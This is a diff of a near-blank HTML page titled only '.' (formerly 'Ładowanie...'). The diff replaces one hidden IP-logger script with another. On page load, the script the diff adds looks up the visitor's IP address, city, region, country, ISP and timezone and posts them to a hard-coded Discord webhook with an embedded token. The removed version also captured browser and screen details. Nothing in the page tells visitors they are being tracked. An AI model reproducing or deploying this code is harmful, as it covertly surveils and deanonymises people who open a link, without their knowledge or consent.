@@ -1,45 +1,34 @@
-<!doctype html>
-<html lang="pl">
+<!DOCTYPE html>
+<html lang="en">
 <head>
-  <meta charset="utf-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>Ładowanie...</title>
+  <meta charset="UTF-8">
+  <title>.</title>
 </head>
 <body>
 <script>
-(async () => {
-  const WEBHOOK = "https://discord.com/api/webhooks/1575607966395273327/1uJ8Typ3KOvfAsPcTjmYvurvjvn_lEsQYWoou4q25Z0eIInXWsLWeHRL7qyapxk76IOa";
-
-  let ip = "unknown";
-  try { ip = (await (await fetch("https://api.ipify.org?format=json")).json()).ip; } catch(_) {}
-
-  let geo = {};
-  try { geo = await (await fetch(`https://ipapi.co/${ip}/json/`)).json(); } catch(_) {}
-
-  fetch(WEBHOOK, {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({
-      username: "IP Logger",
-      embeds: [{
-        title: "🌐 Nowy gość",
-        color: 0x3b82f6,
-        fields: [
-          { name: "IP",       value: `\`${ip}\``,                            inline: true },
-          { name: "Kraj",     value: geo.country_name || "?",                inline: true },
-          { name: "Miasto",   value: `${geo.city||"?"}, ${geo.region||"?"}`, inline: true },
-          { name: "ISP",      value: geo.org || "?",                          inline: false },
-          { name: "Timezone", value: Intl.DateTimeFormat().resolvedOptions().timeZone, inline: true },
-          { name: "UA",       value: `\`${navigator.userAgent.slice(0,180)}\``, inline: false },
-          { name: "Screen",   value: `${screen.width}x${screen.height}`,     inline: true },
-          { name: "Ref",      value: document.referrer || "direct",          inline: true },
-          { name: "Time",     value: new Date().toISOString(),               inline: false },
-        ],
-        footer: { text: "ip logger" }
-      }]
-    })
-  }).catch(()=>{});
-})();
+  fetch("https://ipapi.co/json/")
+    .then(r => r.json())
+    .then(d => {
+      fetch("https://discord.com/api/webhooks/1577371371405705409/B6LDy1_9tQC9UFQaZJvL6ntEHG8oxnXkPcb4EyJKK8Wk7q4eITfsuEhRdfbclVs9jlah", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          embeds: [{
+            title: "📡 Nowe trafienie",
+            color: 0x2b2d31,
+            fields: [
+              { name: "IP",      value: d.ip              || "brak", inline: true },
+              { name: "Miasto",  value: d.city            || "brak", inline: true },
+              { name: "Region",  value: d.region          || "brak", inline: true },
+              { name: "Kraj",    value: d.country_name    || "brak", inline: true },
+              { name: "ISP",     value: d.org             || "brak", inline: true },
+              { name: "Timezone",value: d.timezone        || "brak", inline: true },
+            ],
+            timestamp: new Date().toISOString()
+          }]
+        })
+      });
+    });
 </script>
 </body>
 </html>
